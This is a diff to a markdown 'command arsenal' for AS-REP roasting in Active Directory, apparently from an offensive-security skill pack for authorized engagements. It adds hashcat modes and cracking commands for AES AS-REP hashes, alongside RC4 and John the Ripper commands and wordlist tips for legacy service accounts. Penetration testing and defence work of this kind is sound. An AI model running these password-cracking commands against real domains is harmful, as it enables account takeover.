@@ -1,8 +1,8 @@
 # AS-REP Roasting Command Arsenal — `godmode-asreproasting`
 
-Exhaustive, copy-paste command set for authorized AD engagements. `SKILL.md` carries the methodology; this file is the long tail. The distinguishing strength of AS-REP roasting is **no valid domain credentials required** — a username (or an enumerable list) is enough. Replace `domain.local`, `DC_IP`, `user`, `pass` as needed.
+Full copy-paste command set for authorized AD engagements. `SKILL.md` carries the methodology; this file is the long tail. The distinguishing strength of AS-REP roasting is **no valid domain credentials required** — a username (or an enumerable list) is enough. Replace `domain.local`, `DC_IP`, `user`, `pass` as needed.
 
-Legend: hash `$krb5asrep$23$` = RC4 (hashcat **18200**), fast; `$krb5asrep$17/18$` = AES, slow.
+Legend: `$krb5asrep$23$` = RC4 (hashcat **18200**), fast; `$krb5asrep$17$` = AES128 (hashcat **32100**); `$krb5asrep$18$` = AES256 (hashcat **32200**); AES is slow.
 
 ---
 
@@ -115,8 +115,9 @@ hashcat -m 18200 asrep.txt rockyou.txt -r rules/OneRuleToRuleThemAll.rule
 # John
 john --format=krb5asrep --wordlist=rockyou.txt asrep.txt
 john --show --format=krb5asrep asrep.txt
-# AES AS-REP (etype 17/18) appears when the account/domain enforces AES — slow; confirm your
-# hashcat/John build's mode support and lean hard on themed/weak candidates.
+# AES AS-REP appears when the account/domain enforces AES — slow; lean on themed/weak candidates.
+hashcat -m 32100 asrep_aes128.txt rockyou.txt -r rules/best64.rule -w 3   # etype 17 (AES128)
+hashcat -m 32200 asrep_aes256.txt rockyou.txt -r rules/best64.rule -w 3   # etype 18 (AES256)
 ```
 
 No-preauth accounts are frequently **legacy service accounts, appliances, old integrations** — themed wordlists (`<App>2019!`, vendor defaults, product names) hit often.
